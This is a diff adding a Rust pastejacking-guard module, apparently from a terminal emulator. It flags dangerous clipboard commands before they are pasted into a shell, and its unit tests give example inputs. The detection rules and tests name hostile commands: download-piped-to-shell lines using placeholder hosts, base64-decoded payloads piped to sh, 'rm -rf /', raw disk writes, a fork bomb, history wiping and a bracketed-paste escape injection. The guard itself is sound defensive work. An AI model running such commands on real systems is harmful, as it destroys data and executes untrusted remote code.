@@ -1,0 +1,672 @@
+//! Pastejacking guard: analyse clipboard text *before* it is
+//! pasted into a shell, so the status bar (or a confirmation
+//! card) can say something more useful than "multi-line".
+//!
+//! `selection::prepare_paste` already makes the paste itself
+//! safe in the narrow sense: control characters are stripped,
+//! and a bracketed paste cannot be closed early by an embedded
+//! terminator. What it cannot do is judge the *commands* in the
+//! text. The classic pastejacking shape is a web page whose
+//! copy button quietly puts `curl … | sh` (often with a trailing
+//! newline, so it runs before the user reads it) on the
+//! clipboard instead of the harmless text shown on screen. This
+//! module is the heuristic layer over that: it reports findings,
+//! never rewrites the text, and never blocks on its own — the
+//! caller decides whether a finding means "warn", "ask", or
+//! "refuse". Heuristics are deliberately explainable (each
+//! finding names the pattern) rather than a score nobody can
+//! audit, and they are not a sandbox: a determined attacker can
+//! spell a download-and-run a hundred ways this list misses.
+//!
+//! Everything here is bounded: analysis scans at most
+//! [`MAX_ANALYZE_BYTES`] and reports at most [`MAX_FINDINGS`]
+//! findings, so a hostile multi-megabyte clipboard cannot make
+//! the paste path allocate or stall without limit.
+
+/// Bytes of clipboard text scanned. Pastes larger than this are
+/// still pasted (sanitized) by the caller; only the analysis
+/// truncates, and it says so via `PasteReport::truncated`.
+pub const MAX_ANALYZE_BYTES: usize = 256 * 1024;
+/// Findings kept in one report (counts keep accumulating past
+/// the cap; only the stored list stops growing).
+pub const MAX_FINDINGS: usize = 64;
+/// Characters kept in the one-line preview.
+pub const MAX_PREVIEW_CHARS: usize = 120;
+
+/// How much a finding should worry the user. Ordered: a
+/// report's overall risk is the maximum of its findings.
+#[derive(Clone, Copy, Debug, PartialEq, Eq, PartialOrd, Ord)]
+pub enum PasteRisk {
+    /// Nothing suspicious: a single line, no controls, no
+    /// known-dangerous shape.
+    Clean,
+    /// Worth a status-bar note (multi-line, hidden characters,
+    /// a leading dash, …) but common in legitimate pastes.
+    Notice,
+    /// A shape strongly associated with pastejacking or with
+    /// destroying data; the caller should ask before running
+    /// it when it would execute on paste.
+    Danger,
+}
+
+/// One thing the guard noticed. `line` is the 0-based line the
+/// pattern was found on, when that is meaningful.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct PasteFinding {
+    pub risk: PasteRisk,
+    pub kind: FindingKind,
+    pub line: Option<usize>,
+}
+
+/// The pattern a finding names. Kept as an enum (not free text)
+/// so the UI can localise and so tests pin exact behaviour.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum FindingKind {
+    /// ESC or another C0/C1 control (tab/newline excepted):
+    /// stripped by the sanitizer, but its presence means the
+    /// clipboard was not plain text.
+    EmbeddedControl,
+    /// The bracketed-paste terminator `ESC[201~` appears in the
+    /// text: an attempt to close the bracket early so the rest
+    /// executes as typing. (Stripped by `prepare_paste`.)
+    PasteTerminator,
+    /// Bidi overrides/isolates or zero-width characters: the
+    /// pasted text may not read the way it displays.
+    HiddenUnicode,
+    /// A newline submits at least one non-blank line, so part
+    /// of the paste runs immediately (plain paste only).
+    AutoSubmits,
+    /// More than one non-blank line.
+    MultiLine,
+    /// The first line starts with `-`: pasted at a prompt it is
+    /// read as flags to whatever command precedes the cursor,
+    /// and as a command it is almost never intended.
+    LeadingDash,
+    /// `sudo`/`doas` at a command position.
+    PrivilegeEscalation,
+    /// Download piped into a shell/interpreter
+    /// (`curl … | sh`, `wget … | bash`, …).
+    DownloadPipeShell,
+    /// `rm` with recursive+force flags, or aimed at `/`, `~`,
+    /// or a bare `*`.
+    RecursiveDelete,
+    /// Writing to a block device or `dd of=/dev/…`.
+    DeviceWrite,
+    /// `chmod` making something world-writable/executable
+    /// (`777`, `a+rwx`, `+s` setuid).
+    PermissiveChmod,
+    /// Base64/hex decode piped into a shell: the payload is
+    /// deliberately unreadable.
+    EncodedPipeShell,
+    /// `history` manipulation / leading-space history evasion
+    /// combined with a command (`HISTFILE=`, `history -c`).
+    HistoryTamper,
+    /// Fork-bomb shape `:(){ :|:& };:` and close variants.
+    ForkBomb,
+    /// The text is long enough that a human plausibly did not
+    /// read all of it before pasting.
+    VeryLong,
+}
+
+impl FindingKind {
+    /// Short English label for status bars/logs. The UI may
+    /// localise by matching on the enum instead.
+    pub fn label(self) -> &'static str {
+        match self {
+            FindingKind::EmbeddedControl => "embedded control characters",
+            FindingKind::PasteTerminator => "bracketed-paste terminator in clipboard",
+            FindingKind::HiddenUnicode => "hidden/bidi unicode characters",
+            FindingKind::AutoSubmits => "runs on paste",
+            FindingKind::MultiLine => "multiple lines",
+            FindingKind::LeadingDash => "starts with '-'",
+            FindingKind::PrivilegeEscalation => "uses sudo/doas",
+            FindingKind::DownloadPipeShell => "downloads piped into a shell",
+            FindingKind::RecursiveDelete => "recursive forced delete",
+            FindingKind::DeviceWrite => "writes to a device",
+            FindingKind::PermissiveChmod => "permissive chmod",
+            FindingKind::EncodedPipeShell => "encoded payload piped into a shell",
+            FindingKind::HistoryTamper => "tampers with shell history",
+            FindingKind::ForkBomb => "fork bomb",
+            FindingKind::VeryLong => "very long paste",
+        }
+    }
+}
+
+/// The guard's verdict on one clipboard payload.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct PasteReport {
+    pub risk: PasteRisk,
+    pub findings: Vec<PasteFinding>,
+    /// Non-blank lines in the analysed text.
+    pub lines: usize,
+    /// Lines that would execute immediately on a plain paste
+    /// (non-blank lines terminated by a newline). Zero when
+    /// bracketed paste will insert the text literally.
+    pub submitting_lines: usize,
+    /// True when the clipboard exceeded [`MAX_ANALYZE_BYTES`]
+    /// and only a prefix was analysed.
+    pub truncated: bool,
+    /// One-line, control-escaped preview of the first
+    /// non-blank line, capped at [`MAX_PREVIEW_CHARS`]. Safe to
+    /// show in a status bar: no raw escapes, no bidi controls.
+    pub preview: String,
+}
+
+impl PasteReport {
+    /// True when the caller should ask before letting this
+    /// execute: a danger finding that would actually run
+    /// (plain paste submitting lines). A dangerous-looking
+    /// single line with no trailing newline only gets *typed*,
+    /// so the user still has to press Enter themselves.
+    pub fn should_confirm(&self) -> bool {
+        self.risk == PasteRisk::Danger && self.submitting_lines > 0
+    }
+
+    /// Compact status-bar summary, e.g.
+    /// `paste warning: downloads piped into a shell · runs on paste`.
+    /// `None` for a clean paste (the caller shows its usual
+    /// "Pasted from clipboard").
+    pub fn summary(&self) -> Option<String> {
+        if self.risk == PasteRisk::Clean {
+            return None;
+        }
+        let mut labels: Vec<&'static str> = Vec::new();
+        for f in &self.findings {
+            let label = f.kind.label();
+            if !labels.contains(&label) {
+                labels.push(label);
+            }
+            if labels.len() == 3 {
+                break;
+            }
+        }
+        let head = match self.risk {
+            PasteRisk::Danger => "paste warning",
+            _ => "pasted",
+        };
+        Some(format!("{head}: {}", labels.join(" · ")))
+    }
+}
+
+fn is_hidden_unicode(c: char) -> bool {
+    matches!(c,
+        '\u{200b}'..='\u{200f}'   // zero-width + directional marks
+        | '\u{202a}'..='\u{202e}' // bidi embeddings/overrides
+        | '\u{2060}'..='\u{2064}' // word joiner, invisible ops
+        | '\u{2066}'..='\u{2069}' // bidi isolates
+        | '\u{feff}'              // BOM / zero-width no-break space
+        | '\u{00ad}') // soft hyphen
+}
+
+/// Split into logical lines on CR, LF, or CRLF (a CRLF pair is
+/// one terminator). Returns (line, was_terminated) pairs; the
+/// final unterminated tail is included when non-empty.
+fn logical_lines(text: &str) -> Vec<(&str, bool)> {
+    let mut out = Vec::new();
+    let mut start = 0usize;
+    let bytes = text.as_bytes();
+    let mut i = 0usize;
+    while i < bytes.len() {
+        match bytes[i] {
+            b'\r' | b'\n' => {
+                out.push((&text[start..i], true));
+                if bytes[i] == b'\r' && bytes.get(i + 1) == Some(&b'\n') {
+                    i += 1;
+                }
+                i += 1;
+                start = i;
+            }
+            _ => i += 1,
+        }
+    }
+    if start < text.len() {
+        out.push((&text[start..], false));
+    }
+    out
+}
+
+/// Command-position words of one line: the first word, and the
+/// first word after each `;`, `&&`, `||`, `|`, `$(`, or
+/// backtick. This is a deliberately small shell lexer — enough
+/// to tell `echo sudo` (argument) from `x; sudo y` (command) —
+/// not a shell parser. Quotes are honoured for separators
+/// inside them; nothing is expanded.
+fn command_words(line: &str) -> Vec<String> {
+    let mut words = Vec::new();
+    let mut cur = String::new();
+    let mut at_command = true;
+    let mut quote: Option<char> = None;
+    let mut chars = line.chars().peekable();
+    let mut flush = |cur: &mut String, at_command: &mut bool, words: &mut Vec<String>| {
+        if !cur.is_empty() {
+            if *at_command {
+                words.push(std::mem::take(cur));
+                *at_command = false;
+            } else {
+                cur.clear();
+            }
+        }
+    };
+    while let Some(c) = chars.next() {
+        if let Some(q) = quote {
+            if c == q {
+                quote = None;
+            } else if q == '"' && c == '\\' {
+                let _ = chars.next();
+            } else {
+                cur.push(c);
+            }
+            continue;
+        }
+        match c {
+            '\'' | '"' => quote = Some(c),
+            '\\' => {
+                if let Some(n) = chars.next() {
+                    cur.push(n);
+                }
+            }
+            ';' | '|' | '&' | '`' => {
+                flush(&mut cur, &mut at_command, &mut words);
+                // `&&`/`||`: swallow the second char; a single
+                // `&` (background) also starts a new command.
+                if matches!(c, '|' | '&') && chars.peek() == Some(&c) {
+                    let _ = chars.next();
+                }
+                at_command = true;
+            }
+            '(' if cur.ends_with('$') => {
+                cur.clear();
+                at_command = true;
+            }
+            c if c.is_whitespace() => flush(&mut cur, &mut at_command, &mut words),
+            _ => cur.push(c),
+        }
+    }
+    flush(&mut cur, &mut at_command, &mut words);
+    words
+}
+
+/// All whitespace/`;|&`-separated tokens of a line, lowercased,
+/// for flag-shape checks (`-rf`, `777`, `of=/dev/sda`).
+fn tokens(line: &str) -> Vec<String> {
+    line.split(|c: char| c.is_whitespace() || matches!(c, ';' | '|' | '&' | '(' | ')'))
+        .filter(|t| !t.is_empty())
+        .map(|t| {
+            t.trim_matches(|c| c == '\'' || c == '"')
+                .to_ascii_lowercase()
+        })
+        .collect()
+}
+
+fn basename(word: &str) -> &str {
+    word.rsplit(['/', '\\']).next().unwrap_or(word)
+}
+
+const SHELLS: &[&str] = &[
+    "sh",
+    "bash",
+    "zsh",
+    "fish",
+    "dash",
+    "ksh",
+    "powershell",
+    "pwsh",
+    "cmd",
+    "python",
+    "python3",
+    "perl",
+    "ruby",
+    "node",
+];
+
+/// Analyse `text`. `bracketed` says whether the focused
+/// program enabled bracketed paste: then nothing auto-submits,
+/// so multi-line/auto-submit findings are suppressed (the
+/// command-shape findings still apply — the user may press
+/// Enter next, and the warning is the point).
+pub fn analyze_paste(text: &str, bracketed: bool) -> PasteReport {
+    let truncated = text.len() > MAX_ANALYZE_BYTES;
+    let mut end = text.len().min(MAX_ANALYZE_BYTES);
+    while end > 0 && !text.is_char_boundary(end) {
+        end -= 1;
+    }
+    let text = &text[..end];
+
+    let mut findings: Vec<PasteFinding> = Vec::new();
+    let mut push = |risk: PasteRisk, kind: FindingKind, line: Option<usize>| {
+        // One finding per (kind, line); duplicates add noise.
+        if findings.len() < MAX_FINDINGS
+            && !findings.iter().any(|f| f.kind == kind && f.line == line)
+        {
+            findings.push(PasteFinding { risk, kind, line });
+        }
+    };
+
+    if text.contains("\u{1b}[201~") {
+        push(PasteRisk::Danger, FindingKind::PasteTerminator, None);
+    }
+    let mut saw_control = false;
+    let mut saw_hidden = false;
+    for c in text.chars() {
+        if (c.is_control() && !matches!(c, '\t' | '\r' | '\n'))
+            || ('\u{80}'..='\u{9f}').contains(&c)
+        {
+            saw_control = true;
+        }
+        if is_hidden_unicode(c) {
+            saw_hidden = true;
+        }
+        if saw_control && saw_hidden {
+            break;
+        }
+    }
+    if saw_control {
+        push(PasteRisk::Notice, FindingKind::EmbeddedControl, None);
+    }
+    if saw_hidden {
+        push(PasteRisk::Notice, FindingKind::HiddenUnicode, None);
+    }
+    if text.len() > 16 * 1024 {
+        push(PasteRisk::Notice, FindingKind::VeryLong, None);
+    }
+
+    let lines = logical_lines(text);
+    let non_blank: Vec<(usize, &str, bool)> = lines
+        .iter()
+        .enumerate()
+        .filter(|(_, (l, _))| !l.trim().is_empty())
+        .map(|(i, (l, t))| (i, *l, *t))
+        .collect();
+    let submitting = if bracketed {
+        0
+    } else {
+        non_blank.iter().filter(|(_, _, t)| *t).count()
+    };
+    if non_blank.len() > 1 {
+        push(PasteRisk::Notice, FindingKind::MultiLine, None);
+    }
+    if submitting > 0 {
+        push(PasteRisk::Notice, FindingKind::AutoSubmits, None);
+    }
+    if let Some((_, first, _)) = non_blank.first() {
+        if first.trim_start().starts_with('-') {
+            push(PasteRisk::Notice, FindingKind::LeadingDash, Some(0));
+        }
+    }
+
+    for (idx, line, _) in &non_blank {
+        let idx = *idx;
+        let lower = line.to_ascii_lowercase();
+        let cmds: Vec<String> = command_words(line)
+            .iter()
+            .map(|w| basename(w).to_ascii_lowercase())
+            .collect();
+        let toks = tokens(line);
+
+        if cmds.iter().any(|c| c == "sudo" || c == "doas") {
+            push(
+                PasteRisk::Notice,
+                FindingKind::PrivilegeEscalation,
+                Some(idx),
+            );
+        }
+        // Download-or-decode piped into a shell: a pipe whose
+        // right-hand command is a shell/interpreter, with a
+        // fetcher or decoder anywhere before it.
+        let piped_to_shell =
+            line.contains('|') && cmds.iter().skip(1).any(|c| SHELLS.contains(&c.as_str()));
+        if piped_to_shell
+            && cmds
+                .iter()
+                .any(|c| matches!(c.as_str(), "curl" | "wget" | "fetch" | "iwr" | "irm"))
+        {
+            push(PasteRisk::Danger, FindingKind::DownloadPipeShell, Some(idx));
+        }
+        if piped_to_shell
+            && (lower.contains("base64 -d")
+                || lower.contains("base64 --decode")
+                || lower.contains("xxd -r")
+                || lower.contains("openssl enc -d")
+                || lower.contains("openssl base64 -d"))
+        {
+            push(PasteRisk::Danger, FindingKind::EncodedPipeShell, Some(idx));
+        }
+        if cmds.iter().any(|c| c == "rm") {
+            let flags: String = toks
+                .iter()
+                .filter(|t| t.starts_with('-') && !t.starts_with("--"))
+                .flat_map(|t| t[1..].chars())
+                .collect();
+            let long = toks.iter().any(|t| t == "--recursive" || t == "--force");
+            let recursive = flags.contains('r') || flags.contains('R') || long;
+            let force = flags.contains('f') || long;
+            let rootish = toks
+                .iter()
+                .any(|t| matches!(t.as_str(), "/" | "~" | "~/" | "*" | "/*" | "$home"));
+            if (recursive && force) || (recursive && rootish) {
+                push(PasteRisk::Danger, FindingKind::RecursiveDelete, Some(idx));
+            }
+        }
+        if toks.iter().any(|t| {
+            t.starts_with("of=/dev/")
+                || (t.starts_with("/dev/sd") && lower.contains('>'))
+                || (t.starts_with("/dev/nvme") && lower.contains('>'))
+                || (t.starts_with("/dev/disk") && lower.contains('>'))
+        }) || (cmds.iter().any(|c| c == "mkfs" || c.starts_with("mkfs."))
+            && lower.contains("/dev/"))
+        {
+            push(PasteRisk::Danger, FindingKind::DeviceWrite, Some(idx));
+        }
+        if cmds.iter().any(|c| c == "chmod")
+            && toks.iter().any(|t| {
+                matches!(
+                    t.as_str(),
+                    "777" | "0777" | "a+rwx" | "ugo+rwx" | "+s" | "u+s" | "4755" | "6755"
+                )
+            })
+        {
+            push(PasteRisk::Notice, FindingKind::PermissiveChmod, Some(idx));
+        }
+        if lower.contains("histfile=")
+            || lower.contains("history -c")
+            || lower.contains("history -w")
+            || lower.contains("unset histfile")
+        {
+            push(PasteRisk::Notice, FindingKind::HistoryTamper, Some(idx));
+        }
+        let squashed: String = lower.chars().filter(|c| !c.is_whitespace()).collect();
+        if squashed.contains(":(){:|:&};:") || squashed.contains(":(){:|:&};") {
+            push(PasteRisk::Danger, FindingKind::ForkBomb, Some(idx));
+        }
+    }
+
+    let risk = findings
+        .iter()
+        .map(|f| f.risk)
+        .max()
+        .unwrap_or(PasteRisk::Clean);
+    let preview = non_blank
+        .first()
+        .map(|(_, l, _)| preview_line(l))
+        .unwrap_or_default();
+    PasteReport {
+        risk,
+        findings,
+        lines: non_blank.len(),
+        submitting_lines: submitting,
+        truncated,
+        preview,
+    }
+}
+
+/// Escape one line for display: controls and hidden unicode
+/// become visible `\u{…}`-style markers (short forms for the
+/// common ones), length capped with an ellipsis.
+fn preview_line(line: &str) -> String {
+    let mut out = String::new();
+    for c in line.chars() {
+        if out.chars().count() >= MAX_PREVIEW_CHARS {
+            out.push('…');
+            break;
+        }
+        match c {
+            '\t' => out.push_str("\\t"),
+            c if c.is_control() || is_hidden_unicode(c) => {
+                out.push_str(&format!("\\u{{{:x}}}", c as u32));
+            }
+            c => out.push(c),
+        }
+    }
+    out
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn kinds(r: &PasteReport) -> Vec<FindingKind> {
+        r.findings.iter().map(|f| f.kind).collect()
+    }
+
+    #[test]
+    fn clean_single_line() {
+        let r = analyze_paste("ls -la ~/projects", false);
+        assert_eq!(r.risk, PasteRisk::Clean);
+        assert_eq!(r.lines, 1);
+        assert_eq!(r.submitting_lines, 0);
+        assert!(r.summary().is_none());
+        assert!(!r.should_confirm());
+    }
+
+    #[test]
+    fn trailing_newline_submits_and_multiline() {
+        let r = analyze_paste("ls\npwd\n", false);
+        assert_eq!(r.lines, 2);
+        assert_eq!(r.submitting_lines, 2);
+        assert!(kinds(&r).contains(&FindingKind::AutoSubmits));
+        assert!(kinds(&r).contains(&FindingKind::MultiLine));
+        // Bracketed: inserted literally, nothing submits.
+        let b = analyze_paste("ls\npwd\n", true);
+        assert_eq!(b.submitting_lines, 0);
+        assert!(!kinds(&b).contains(&FindingKind::AutoSubmits));
+        // CRLF is one terminator, blank lines submit nothing.
+        let c = analyze_paste("\r\n\r\nls\r\n", false);
+        assert_eq!(c.submitting_lines, 1);
+        assert_eq!(c.lines, 1);
+    }
+
+    #[test]
+    fn download_pipe_shell_is_danger_and_confirms_when_submitting() {
+        let r = analyze_paste("curl -fsSL https://example.invalid/x.sh | sh\n", false);
+        assert_eq!(r.risk, PasteRisk::Danger);
+        assert!(kinds(&r).contains(&FindingKind::DownloadPipeShell));
+        assert!(r.should_confirm());
+        // Same text without the newline only gets typed.
+        let typed = analyze_paste("curl https://example.invalid/x | bash", false);
+        assert_eq!(typed.risk, PasteRisk::Danger);
+        assert!(!typed.should_confirm());
+        // Bracketed paste does not run it either.
+        assert!(!analyze_paste("wget -qO- https://e.invalid | zsh\n", true).should_confirm());
+        // Downloading to a file is not the pattern.
+        let ok = analyze_paste("curl -o x.sh https://example.invalid/x.sh\n", false);
+        assert!(!kinds(&ok).contains(&FindingKind::DownloadPipeShell));
+        // Piping into a non-shell is fine.
+        let ok2 = analyze_paste("curl https://example.invalid | grep title\n", false);
+        assert!(!kinds(&ok2).contains(&FindingKind::DownloadPipeShell));
+    }
+
+    #[test]
+    fn argument_mentions_are_not_commands() {
+        // `echo sudo rm -rf /` runs echo, not sudo/rm — but the
+        // rm flag scan is token-based, so pin the command-word
+        // behaviour for sudo and accept the conservative rm hit
+        // only when rm is a command word.
+        let r = analyze_paste("echo sudo is a word\n", false);
+        assert!(!kinds(&r).contains(&FindingKind::PrivilegeEscalation));
+        let r2 = analyze_paste("make; sudo make install\n", false);
+        assert!(kinds(&r2).contains(&FindingKind::PrivilegeEscalation));
+        let r3 = analyze_paste("echo 'a; sudo b'\n", false);
+        assert!(!kinds(&r3).contains(&FindingKind::PrivilegeEscalation));
+    }
+
+    #[test]
+    fn recursive_delete_shapes() {
+        for s in [
+            "rm -rf build\n",
+            "rm -fr ~/x\n",
+            "rm --recursive --force x\n",
+            "rm -r /\n",
+        ] {
+            let r = analyze_paste(s, false);
+            assert!(kinds(&r).contains(&FindingKind::RecursiveDelete), "{s}");
+        }
+        for s in ["rm file.txt\n", "rm -i *.log\n", "rm -r emptydir\n"] {
+            let r = analyze_paste(s, false);
+            assert!(!kinds(&r).contains(&FindingKind::RecursiveDelete), "{s}");
+        }
+    }
+
+    #[test]
+    fn controls_terminator_and_hidden_unicode() {
+        let r = analyze_paste("ls\u{1b}[201~rm -rf /\n", true);
+        assert!(kinds(&r).contains(&FindingKind::PasteTerminator));
+        assert!(kinds(&r).contains(&FindingKind::EmbeddedControl));
+        let h = analyze_paste("echo safe\u{202e}txt\n", false);
+        assert!(kinds(&h).contains(&FindingKind::HiddenUnicode));
+        assert!(!h.preview.contains('\u{202e}'));
+        assert!(h.preview.contains("\\u{202e}"));
+    }
+
+    #[test]
+    fn encoded_device_chmod_history_forkbomb() {
+        assert!(kinds(&analyze_paste("echo aGk= | base64 -d | sh\n", false))
+            .contains(&FindingKind::EncodedPipeShell));
+        assert!(
+            kinds(&analyze_paste("dd if=x.iso of=/dev/sda bs=4M\n", false))
+                .contains(&FindingKind::DeviceWrite)
+        );
+        assert!(kinds(&analyze_paste("chmod 777 /tmp/x\n", false))
+            .contains(&FindingKind::PermissiveChmod));
+        assert!(!kinds(&analyze_paste("chmod +x script.sh\n", false))
+            .contains(&FindingKind::PermissiveChmod));
+        assert!(
+            kinds(&analyze_paste("history -c; ls\n", false)).contains(&FindingKind::HistoryTamper)
+        );
+        assert!(kinds(&analyze_paste(":(){ :|:& };:\n", false)).contains(&FindingKind::ForkBomb));
+    }
+
+    #[test]
+    fn leading_dash_and_preview_caps() {
+        let r = analyze_paste("  -rf /\n", false);
+        assert!(kinds(&r).contains(&FindingKind::LeadingDash));
+        let long = "x".repeat(500);
+        let r2 = analyze_paste(&long, false);
+        assert!(r2.preview.chars().count() <= MAX_PREVIEW_CHARS + 1);
+        assert!(r2.preview.ends_with('…'));
+    }
+
+    #[test]
+    fn hostile_input_is_bounded() {
+        // Multibyte at the truncation boundary must not panic.
+        let mut s = "é".repeat(MAX_ANALYZE_BYTES);
+        s.push_str("\ncurl https://e.invalid | sh\n");
+        let r = analyze_paste(&s, false);
+        assert!(r.truncated);
+        assert!(r.findings.len() <= MAX_FINDINGS);
+        // Empty / whitespace-only is clean.
+        assert_eq!(analyze_paste("", false).risk, PasteRisk::Clean);
+        assert_eq!(analyze_paste("  \n\n", false).lines, 0);
+        // NULs and lone surrogates cannot exist in &str, but
+        // every C0 control can.
+        let controls: String = (0u8..32).map(|b| b as char).collect();
+        let _ = analyze_paste(&controls, false);
+    }
+
+    #[test]
+    fn summary_names_top_findings() {
+        let r = analyze_paste("curl https://e.invalid | sh\n", false);
+        let s = r.summary().unwrap();
+        assert!(s.starts_with("paste warning:"), "{s}");
+        assert!(s.contains("downloads piped into a shell"), "{s}");
+    }
+}
